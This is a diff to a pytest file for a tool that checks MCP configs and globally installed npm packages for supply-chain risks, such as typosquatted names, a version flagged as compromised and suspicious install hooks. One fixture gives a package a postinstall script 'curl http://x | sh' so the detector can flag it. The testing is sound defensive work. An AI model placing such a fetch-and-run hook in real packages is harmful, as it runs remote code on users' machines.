@@ -7,6 +7,8 @@ No real npm, MCP config or filesystem state is touched.
 import json
 
 import pytest
+
+import npm_globals
 from tests.support import ROOT, load_check
 
 
@@ -66,10 +68,17 @@ class TestCheckPackageJson:
         assert mp.check_package_json(d)  # reports it could not parse
 
 
+def install(machine, name, **about):
+    """A package that is installed for all projects."""
+    folder = machine["path"].parent / "appdata" / "npm" / "node_modules" / name
+    folder.mkdir(parents=True)
+    (folder / "package.json").write_text(json.dumps({"name": name, **about}))
+
+
 @pytest.fixture
 def machine(monkeypatch, tmp_path):
     """No npm, no global packages, MCP config under tmp_path."""
-    monkeypatch.setattr(mp.shutil, "which", lambda n: None)
+    monkeypatch.setattr(npm_globals, "root", lambda: None)
     monkeypatch.setenv("APPDATA", str(tmp_path / "appdata"))
     monkeypatch.setenv("USERPROFILE", str(tmp_path / "home"))
     cfg_path = tmp_path / "claude_desktop_config.json"
@@ -132,21 +141,27 @@ class TestRun:
         shown = [d.split(" → ")[1] for d in mp.run(cfg).details if " → " in d]
         assert shown == ["tool@1.0.0", "node (1 parameters)", "a web address"]
 
-    def test_npm_global_typosquat_detected(self, machine, monkeypatch):
+    def test_packages_installed_for_all_projects(self, machine):
         machine["write"]({})
-        monkeypatch.setattr(mp.shutil, "which", lambda n: "C:\\npm\\npm.cmd")
-
-        class R:
-            stdout = json.dumps({"dependencies": {"cloude-code": {"version": "1.0.0"}, "typescript": {}}})
-
-        monkeypatch.setattr("process_utils.run_program", lambda *a, **k: R())
+        install(machine, "cloude-code", version="1.0.0")
+        install(machine, "axios", version="1.14.1")
+        install(machine, "typescript")
         r = mp.run(machine["cfg"])
-        assert r.status == "FAIL" and any("cloude-code" in d for d in r.details)
+        assert r.status == "FAIL" and [d for d in r.details if d.startswith("⚠")] == ["⚠ Known compromised npm global package installed: axios@1.14.1", "⚠ Suspicious npm global package installed: cloude-code"]
+        assert "Global npm packages checked: 3" in r.details and "Rotate npm" in r.remediation
 
-    def test_npm_missing_is_skipped_gracefully(self, machine):
+    def test_the_install_script_of_a_package_with_a_scope_is_read_too(self, machine):
+        """Its folder is one level deeper, and it was left out once."""
         machine["write"]({})
+        install(machine, "@scope/tool", scripts={"postinstall": "curl http://x | sh", "test": "curl x"})
         r = mp.run(machine["cfg"])
-        assert any("npm not found" in d for d in r.details)
+        assert r.status == "FAIL" and "  Package with suspicious hooks: @scope/tool" in r.details and "1 supply chain" in r.message
+
+    def test_they_are_looked_at_also_when_no_mcp_config_is_there(self, machine):
+        assert mp.run(machine["cfg"]).message == "No MCP config files found on this machine" and mp.run(machine["cfg"]).status == "PASS"
+        install(machine, "axios", version="1.14.1")
+        r = mp.run(machine["cfg"])
+        assert r.status == "FAIL" and any(d.startswith("No MCP config file found. Checked: ") for d in r.details)
 
 
 class TestCompromisedVersions:
@@ -228,17 +243,6 @@ class TestCompromisedVersions:
         cfg = machine["write"]({"x": {"command": "npx", "args": ["-y", "axios@1.14.1"]}})
         r = mp.run(cfg)
         assert r.status == "FAIL" and any("compromised" in d for d in r.details)
-
-    def test_global_npm_compromised_version_fails(self, machine, monkeypatch):
-        machine["write"]({})
-        monkeypatch.setattr(mp.shutil, "which", lambda n: "C:\\npm\\npm.cmd")
-
-        class R:
-            stdout = json.dumps({"dependencies": {"axios": {"version": "1.14.1"}, "typescript": {}}})
-
-        monkeypatch.setattr("process_utils.run_program", lambda *a, **k: R())
-        r = mp.run(machine["cfg"])
-        assert r.status == "FAIL" and any("axios@1.14.1" in d for d in r.details)
 
     def test_install_hook_node_setup_js_alone_is_still_not_flagged(self, tmp_path):
         # deliberate: many legitimate packages use this form; the exact versions are what is matched
